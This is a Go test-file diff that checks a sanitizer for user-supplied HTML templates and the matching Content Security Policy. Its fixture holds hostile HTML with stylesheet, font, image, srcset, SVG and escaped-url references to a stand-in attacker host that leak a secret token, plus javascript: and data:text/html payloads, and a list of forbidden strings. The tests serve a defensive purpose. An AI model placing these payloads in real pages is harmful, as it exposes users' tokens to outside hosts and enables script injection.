@@ -56,6 +56,100 @@ func TestCustomTemplateCSPForbidsScripts(t *testing.T) {
 	}
 }
 
+func TestSanitizeRenderedCustomTemplateBlocksExternalSubresources(t *testing.T) {
+	raw := `<!doctype html><html><head>` +
+		`<meta name="referrer" content="unsafe-url">` +
+		`<meta property="og:image" content="https://attacker.example/og.png?sub=secret-token">` +
+		`<link rel="preconnect" href="https://attacker.example">` +
+		`<link rel="stylesheet" href="https://attacker.example/leak.css?sub=secret-token">` +
+		`<link rel="stylesheet" href="/local.css">` +
+		`<style>@import "https://attacker.example/import.css"; @import url(/local-import.css); body{background:url("https://attacker.example/pixel?sub=secret-token");color:red} .local{background-image:url(/local.png)} @font-face{font-family:Remote;src:url(https://attacker.example/font.woff2)} @font-face{font-family:Local;src:url(/local.woff2)}</style>` +
+		`</head><body>` +
+		`<img src="https://attacker.example/pixel?sub=secret-token" srcset="https://attacker.example/a.png 1x, /local.png 2x" referrerpolicy="unsafe-url">` +
+		`<img src="/same-origin.png" srcset="data:image/png;base64,AAAA 1x, /local-2x.png 2x">` +
+		`<picture><source srcset="//attacker.example/picture.png 1x, /picture.png 2x"><img src="/picture.png"></picture>` +
+		`<input type="image" src="https://attacker.example/button.png">` +
+		`<video poster="https://attacker.example/poster.png" src="https://attacker.example/video.mp4"></video>` +
+		`<audio src="/local.mp3"></audio>` +
+		`<div style="background-image:image-set('https://attacker.example/set.png' 1x);color:blue"></div>` +
+		`<div style="background-image:u\72l(https://attacker.example/escaped.png)"></div>` +
+		`<img src="\\attacker.example/backslash.png">` +
+		`<template><img src="https://attacker.example/template.png"></template>` +
+		`<div style="background-image:url('/local-bg.png');color:green"></div>` +
+		`<a href="https://example.com/help" referrerpolicy="unsafe-url">help</a>` +
+		`<svg><a href="/local"><text>local</text></a><animate attributeName="href" values="/local;javascript:alert(1)"></animate><set attributeName="href" to="data:text/html,evil"></set><animateMotion path="M0,0 L10,10"></animateMotion><image href="https://attacker.example/svg.png"></image><use href="https://attacker.example/icons.svg#x"></use><use href="#local-icon"></use></svg>` +
+		`</body></html>`
+	out, err := SanitizeRenderedCustomTemplate(raw, "testnonce123")
+	if err != nil {
+		t.Fatalf("sanitize failed: %v", err)
+	}
+	lower := strings.ToLower(out)
+	for _, forbidden := range []string{
+		"attacker.example",
+		"secret-token",
+		"referrerpolicy",
+		"name=\"referrer\"",
+		"unsafe-url",
+		"@import",
+		"<animate",
+		"<set",
+		"javascript:",
+		"data:text/html",
+	} {
+		if strings.Contains(lower, forbidden) {
+			t.Fatalf("sanitized output still contains %q:\n%s", forbidden, out)
+		}
+	}
+	for _, want := range []string{
+		`href="/local.css"`,
+		`src="/same-origin.png"`,
+		`srcset="data:image/png;base64,AAAA 1x, /local-2x.png 2x"`,
+		`srcset="/picture.png 2x"`,
+		`src="/local.mp3"`,
+		`url(/local.png)`,
+		`url(/local.woff2)`,
+		`url(&#39;/local-bg.png&#39;)`,
+		`href="https://example.com/help"`,
+		`href="#local-icon"`,
+		"color:red",
+		"color:blue",
+		"color:green",
+	} {
+		if !strings.Contains(out, want) {
+			t.Fatalf("sanitized output missing %q:\n%s", want, out)
+		}
+	}
+}
+
+func TestCustomTemplateCSPBlocksExternalResources(t *testing.T) {
+	for name, csp := range map[string]string{
+		"public":  CustomTemplateCSP("abc123"),
+		"preview": PreviewCustomTemplateCSP("abc123"),
+	} {
+		for _, want := range []string{
+			"script-src 'none'",
+			"style-src 'self' 'nonce-abc123' 'unsafe-inline'",
+			"img-src 'self' data:",
+			"font-src 'self' data:",
+			"media-src 'self' data:",
+			"connect-src 'none'",
+			"prefetch-src 'none'",
+		} {
+			if !strings.Contains(csp, want) {
+				t.Fatalf("%s CSP missing %q: %s", name, want, csp)
+			}
+		}
+		for _, forbidden := range []string{"https:", "http:", "connect-src 'self'", "allow-scripts", "allow-same-origin"} {
+			if strings.Contains(csp, forbidden) {
+				t.Fatalf("%s CSP contains forbidden %q: %s", name, forbidden, csp)
+			}
+		}
+	}
+	if !strings.Contains(PreviewCustomTemplateCSP("abc123"), "sandbox") {
+		t.Fatalf("custom preview CSP must include sandbox: %s", PreviewCustomTemplateCSP("abc123"))
+	}
+}
+
 func TestValidateCustomTemplateRejectsRecursiveDefines(t *testing.T) {
 	raw := `{{define "x"}}<div>{{template "x" .}}</div>{{end}}<html><body>{{template "x" .}}</body></html>`
 	if _, err := ValidateCustomTemplate(raw); err == nil {
